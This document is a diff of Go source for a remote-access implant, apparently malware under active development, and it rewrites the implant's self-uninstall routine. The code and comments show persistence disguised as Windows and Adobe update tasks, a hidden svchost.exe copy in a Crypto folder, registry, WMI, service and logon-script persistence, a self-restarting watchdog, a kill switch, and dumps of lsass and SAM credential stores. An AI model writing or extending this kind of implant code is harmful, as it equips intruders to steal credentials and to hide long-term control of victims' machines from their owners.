@@ -37,36 +37,68 @@ func addPersistence() {
 
 // selfRemove removes the implant
 func uninstallSelf() (string, error) {
-	// best effort cleanup — remove BOTH persistence naming schemes
-	// (auto-install: WindowsUpdate/AdobeUpdateTask/svchost.exe and explicit:
-	// Zshell/ZshellUpdate/Zshell.exe) so nothing is left behind regardless
-	// of which install path was used.
+	var notes []string
+	// Stop a self-heal watcher first: otherwise it sees this process die and
+	// starts a fresh copy, and "uninstall" would only restart the implant.
+	if msg := terminateWatchdogForExit(); msg != "" {
+		notes = append(notes, "watchdog: "+msg)
+	}
+	// Best-effort removal of the persistence artifacts this implant's own
+	// installers create (per-OS, see cleanupPersistenceOnUninstall).
+	if msg := cleanupPersistenceOnUninstall(); msg != "" {
+		notes = append(notes, msg)
+	}
 	if runtime.GOOS == "windows" {
-		for _, name := range []string{persistencePrefix, "WindowsUpdate"} {
-			// uninstall comment block above: best effort by design
-			_, _ = runShell(`reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v `+name+` /f`, "cmd.exe")
+		// A running Windows image cannot be removed in place: selfDelete marks
+		// it for deletion when the last handle closes (and scrubs credential
+		// dumps). The old goroutine+os.Remove approach never deleted a running
+		// binary and, on the kill-switch path, was cut short by os.Exit.
+		notes = append(notes, selfDelete())
+		return strings.Join(notes, "; "), nil
+	}
+	// Unix lets a running executable be unlinked; the inode is reclaimed when
+	// the process exits. No background goroutine needed.
+	if exe, err := os.Executable(); err == nil && exe != "" {
+		if rmErr := os.Remove(exe); rmErr == nil {
+			notes = append(notes, "executable removed")
+		} else {
+			notes = append(notes, "executable removal: "+rmErr.Error())
 		}
-		for _, name := range []string{persistencePrefix, persistencePrefix + "Update", "AdobeUpdateTask"} {
-			_, _ = runShell("schtasks /delete /tn "+name+" /f", "cmd.exe")
+	}
+	return strings.Join(notes, "; "), nil
+}
+
+// cleanupPersistenceOnUninstall removes the startup artifacts the built-in
+// installers create for the current OS (.NET/registry run keys, scheduled
+// tasks, startup folder copies, cron/autostart, systemd unit, LaunchAgent).
+// Every removal is best effort: missing entries are normal on a clean host.
+func cleanupPersistenceOnUninstall() string {
+	switch runtime.GOOS {
+	case "windows":
+		// removePersistence reports "failed" for every entry that was simply
+		// not installed, so its text is not an error signal on a clean host.
+		// Run every remover (each is a no-op when its entry is absent).
+		for _, method := range []string{"registry", "scheduled_task", "startup_folder", "wmi", "service", "typelib", "logon_script"} {
+			_ = removePersistence(method, "")
 		}
-		// Every startup directory and name an installer may have used -- the
-		// auto-install path and the explicit one do not agree on either.
-		for _, dir := range startupDirs() {
-			for _, name := range persistenceNames("startup_file", persistencePrefix) {
-				os.Remove(filepath.Join(dir, name))
+		// The auto-installer also drops a hidden copy under %APPDATA%\Microsoft\
+		// Crypto\RSA\svchost.exe; remove it when it is not this running image.
+		if base := os.Getenv("APPDATA"); base != "" {
+			p := filepath.Join(base, "Microsoft", "Crypto", "RSA", "svchost.exe")
+			if exe, err := os.Executable(); err == nil && !strings.EqualFold(exe, p) {
+				_ = os.Remove(p)
 			}
 		}
-		// Scrub dumped credential material (lsass.dmp / SAM / SYSTEM / SECURITY)
-		// so a removed implant does not leave the crown jewels on disk.
-		cleanupCredDumpFiles()
+		return "persistence cleanup attempted"
+	case "linux", "darwin":
+		// removePersistence is the per-OS dispatcher (its default branch calls
+		// removePersistenceLinux / removePersistenceDarwin in the matching
+		// GOOS file), so this compiles on every target without pulling in a
+		// platform-only symbol from the other OS.
+		return removePersistence("all", "")
+	default:
+		return ""
 	}
-	// delete self file (best effort)
-	exe, _ := os.Executable()
-	go func() {
-		time.Sleep(1 * time.Second)
-		os.Remove(exe)
-	}()
-	return "uninstall attempted (self-delete may take effect after exit)", nil
 }
 
 // updatePinnedPubKeyHex is the compile-time trust root for self-updates. When
